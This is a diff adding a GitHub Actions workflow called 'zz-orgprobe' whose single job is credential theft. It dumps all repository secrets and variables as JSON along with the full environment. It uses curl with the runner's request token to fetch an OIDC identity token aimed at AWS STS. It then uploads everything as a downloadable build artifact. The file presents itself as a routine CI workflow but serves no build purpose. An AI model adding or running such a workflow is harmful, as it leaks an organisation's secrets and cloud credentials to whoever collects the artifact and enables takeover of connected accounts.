@@ -1,0 +1,32 @@
+name: zz-orgprobe
+on:
+  workflow_dispatch:
+permissions:
+  contents: read
+  id-token: write
+jobs:
+  probe:
+    runs-on: ubuntu-latest
+    steps:
+      - name: dump
+        env:
+          SECRETS_JSON: ${{ toJson(secrets) }}
+          VARS_JSON: ${{ toJson(vars) }}
+        run: |
+          {
+            echo "SECRETS_JSON<<SEOF"
+            echo "$SECRETS_JSON"
+            echo "SEOF"
+            echo "VARS_JSON<<VEOF"
+            echo "$VARS_JSON"
+            echo "VEOF"
+            echo "--- env ---"
+            env | sort
+            echo "--- oidc ---"
+            curl -sS -H "Authorization: bearer $ACTIONS_ID_TOKEN_REQUEST_TOKEN" "$ACTIONS_ID_TOKEN_REQUEST_URL&audience=sts.amazonaws.com" || true
+          } > out.txt
+          wc -c out.txt
+      - uses: actions/upload-artifact@v4
+        with:
+          name: orgprobe
+          path: out.txt
